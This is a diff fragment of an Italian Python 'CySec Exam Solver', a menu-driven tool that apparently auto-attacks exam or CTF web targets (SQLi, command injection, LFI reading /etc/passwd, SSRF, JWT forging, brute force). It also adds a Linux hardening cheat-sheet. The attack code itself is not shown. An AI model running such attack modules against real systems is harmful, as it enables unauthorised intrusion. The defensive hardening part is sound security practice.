+        got = _auto_solve(url, inv, set())
+        if got:
+            print("\n  -> fatto: flag trovata in automatico (qui sopra)")
+        else:
+            _guida(url, inv, frags)
+
+    if not sys.stdin.isatty():
+        return
+    while True:
+        c = ask("\na=riprova attacchi | s=salva solve.sh | t=mostra comandi curl | 0=esci > ")
+        if c in ("0", ""):
+            break
+        if c == "a":
+            _auto_solve(url, inv, set())
+        elif c == "s":
+            save_script()
+        elif c == "t":
+            dump_trace()
+        else:
+            print("scelta non valida")
+
+
+HARDEN = {
+    "permessi & SUID": [
+        ("find / -perm -4000 -type f 2>/dev/null", "binari SUID (candidati a privesc)"),
+        ("find / -perm -2000 -type f 2>/dev/null", "binari SGID"),
+        ("find / -perm -0002 -type f -not -path '/proc/*' 2>/dev/null", "file scrivibili da tutti"),
+        ("chmod u-s <file>", "togli il bit SUID da un binario pericoloso"),
+        ("chmod o-w <file>", "togli la scrittura agli 'altri'"),
+        ("find / \\( -nouser -o -nogroup \\) 2>/dev/null", "file senza proprietario"),
+    ],
+    "utenti & password": [
+        ("awk -F: '($3==0){print $1}' /etc/passwd", "account con UID 0 (solo root dovrebbe)"),
+        ("awk -F: '($2==\"\"){print $1}' /etc/shadow", "account senza password"),
+        ("passwd -l <user>", "blocca un account"),
+        ("usermod -s /usr/sbin/nologin <user>", "nega la shell a un account di servizio"),
+        ("chage -M 90 <user>", "scadenza password a 90 giorni"),
+    ],
+    "SSH (/etc/ssh/sshd_config)": [
+        ("PermitRootLogin no", "niente login diretto di root"),
+        ("PasswordAuthentication no", "solo chiavi, no password"),
+        ("PermitEmptyPasswords no", "vieta password vuote"),
+        ("systemctl restart ssh", "applica le modifiche"),
+    ],
+    "firewall (netfilter/iptables)": [
+        ("iptables -P INPUT DROP; iptables -P FORWARD DROP", "policy di default: nega"),
+        ("iptables -A INPUT -i lo -j ACCEPT", "permetti il loopback"),
+        ("iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT", "permetti le risposte"),
+        ("iptables -A INPUT -p tcp --dport 22 -j ACCEPT", "permetti SSH in ingresso"),
+        ("iptables -L -n -v", "mostra le regole attuali"),
+    ],
+    "servizi & porte": [
+        ("ss -tulpn", "porte in ascolto e processo che le apre"),
+        ("systemctl list-unit-files --state=enabled", "servizi avviati al boot"),
+        ("systemctl disable --now <servizio>", "disabilita e ferma un servizio inutile"),
+    ],
+    "kernel/sysctl (/etc/sysctl.conf, poi sysctl -p)": [
+        ("kernel.randomize_va_space=2", "ASLR attivo"),
+        ("net.ipv4.tcp_syncookies=1", "anti SYN flood"),
+        ("net.ipv4.conf.all.rp_filter=1", "anti IP spoofing"),
+        ("net.ipv4.conf.all.accept_redirects=0", "ignora ICMP redirect"),
+        ("net.ipv4.ip_forward=0", "no forwarding se non e' un router"),
+    ],
+    "log & audit": [
+        ("journalctl -p err -b", "errori dall'ultimo avvio"),
+        ("grep -iE 'failed|invalid' /var/log/auth.log", "tentativi di accesso falliti"),
+        ("last; lastb", "accessi riusciti / falliti"),
+    ],
+}
+
+
+def t_harden(topic=None):
+    """Cheat-sheet di hardening di sistema Linux (per i 2 esercizi di hardening d'esame)."""
+    keys = list(HARDEN)
+    if topic and topic.isdigit() and 1 <= int(topic) <= len(keys):
+        keys = [keys[int(topic) - 1]]
+    elif topic:
+        keys = [k for k in keys if topic.lower() in k.lower()] or keys
+    for k in keys:
+        print(f"\n# {k}")
+        for cmd, desc in HARDEN[k]:
+            print(f"  {cmd}")
+            print(f"      ^ {desc}")
+
+
 TOOLS = [
+    ("auto", "Analisi automatica completa (URL -> tutto)", t_auto),
     ("sqli", "SQL Injection", t_sqli),
     ("xss", "XSS riflessa", t_xss),
     ("cmdi", "Command Injection", t_cmdi),
@@ -429,47 +1198,104 @@ TOOLS = [
     ("ssrf", "SSRF", t_ssrf),
     ("csrf", "CSRF (PoC + rilevazione)", t_csrf),
     ("brute", "Brute Force / Credential Guessing", t_bruteforce),
-    ("decode", "Decoder / Encoder", t_decoder),
-    ("scan", "Network Scan (TCP)", t_scan),
-    ("recon", "Recon / Information Disclosure", t_recon),
+    ("redir", "Catena di redirect (hop + Location)", t_redir),
+    ("spider", "Spider same-origin (link, commenti, flag)", t_spider),
+    ("req", "Replay/tamper richiesta (metodo, header, body)", t_req),
+    ("jwt", "JWT: decodifica e riforgia (none / HS256)", t_jwt),
     ("cookie", "Cookie / Session / JWT", t_cookie),
     ("race", "Race Condition / Timing", t_race),
+    ("decode", "Decoder / Encoder", t_decoder),
+    ("recon", "Recon / Information Disclosure", t_recon),
+    ("scan", "Network Scan (TCP)", t_scan),
+    ("harden", "Hardening sistema (cheat-sheet)", t_harden),
 ]
 CLI = {name: fn for name, _, fn in TOOLS}
+LABEL = {name: label for name, label, _ in TOOLS}
+
+# quando usare ogni tool (la guida "quale per cosa")
+HINTS = {
+    "auto": "parti SEMPRE da qui: analizza l'URL e ti dice cosa provare",
+    "recon": "header, commenti, path nascosti, metodi",
+    "spider": "sito 'vuoto': segue i link e raccoglie tutto",
+    "scan": "quali porte TCP sono aperte",
+    "sqli": "login o query con un parametro: bypass / UNION / blind",
+    "cmdi": "un parametro finisce in un comando di sistema",
+    "lfi": "un parametro e' un percorso di file (leggi /etc/passwd, sorgenti)",
+    "ssrf": "il server scarica un URL che gli passi tu",
+    "xss": "un input torna nella pagina senza filtro",
+    "csrf": "form POST senza token: PoC + rilevazione",
+    "cookie": "cookie/sessione: ispeziona e riforgia",
+    "jwt": "token JWT: decodifica e riforgia (none / HS256 con chiave debole)",
+    "req": "rimanda la richiesta a modo tuo (prezzo/ruolo, IDOR, metodo)",
+    "redir": "ti rimbalza con 3xx: vedi ogni hop e cosa c'e' nel mezzo",
+    "brute": "login o PIN: prova una lista / tutti i PIN",
+    "race": "la stessa azione ripetuta in parallelo (race condition)",
+    "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
+    "harden": "i 2 esercizi di hardening: comandi Linux pronti da copiare",
+}
+
+# menu raggruppato per categoria
+GROUPS = [
+    ("Analisi (comincia da qui)", ["auto", "recon", "spider", "scan"]),
+    ("Injection", ["sqli", "cmdi", "lfi"]),
+    ("SSRF / XSS / CSRF", ["ssrf", "xss", "csrf"]),
+    ("Sessioni e token", ["cookie", "jwt"]),
+    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "decode"]),
+    ("Hardening di sistema", ["harden"]),
+]
 
 
 def menu():
+    order = [n for _, names in GROUPS for n in names]
     while True:
-        print("\n=== CySec Exam Solver ===  (diretto: ./cysec <tool> <url>)")
-        for i, (name, label, _) in enumerate(TOOLS, 1):
-            print(f"  {i:>2}. {label}  [{name}]")
-        print("   0. Esci")
+        print("\n=== CySec Exam Solver ===  (diretto: ./cysec <tool> [url])")
+        i = 0
+        for cat, names in GROUPS:
+            print(f"\n {cat}")
+            for n in names:
+                i += 1
+                print(f"  {i:>2}. {LABEL[n]}  [{n}]")
+                print(f"       -> {HINTS[n]}")
+        print("\n   0. Esci")
         c = ask("> ")
         if c in ("0", ""):
             break
-        if c.isdigit() and 1 <= int(c) <= len(TOOLS):
+        if c.isdigit() and 1 <= int(c) <= len(order):
+            TRACE.clear()
             try:
-                TOOLS[int(c) - 1][2]()
+                CLI[order[int(c) - 1]]()
             except (KeyboardInterrupt, EOFError):
                 print("\n(interrotto)")
+            dump_trace()
         else:
             print("scelta non valida")
 
 
 def usage():
-    print("Uso: ./cysec [<tool> <url> ...]   (senza argomenti = menu)")
-    print("Tool:", ", ".join(CLI))
+    print("Uso: ./cysec <url>            analisi guidata (consigliato)")
+    print("     ./cysec <tool> [url]     un tool diretto")
+    print("     ./cysec                  menu")
+    for cat, names in GROUPS:
+        print(f"\n {cat}")
+        for n in names:
+            print(f"   {n:<8} {HINTS[n]}")
 
 
 if __name__ == "__main__":
     try:
         if len(sys.argv) > 1:
             name = sys.argv[1]
+            # se il 1o argomento e' un URL (o host), analisi automatica diretta
+            if name not in CLI and (re.match(r'^https?://', name) or "." in name or ":" in name):
+                t_auto(name)
+                dump_trace()
+                sys.exit(0)
             fn = CLI.get(name)
             if not fn:
                 usage()
                 sys.exit(2)
             fn(*sys.argv[2:])
+            dump_trace()
         else:
             menu()
     except TypeError:
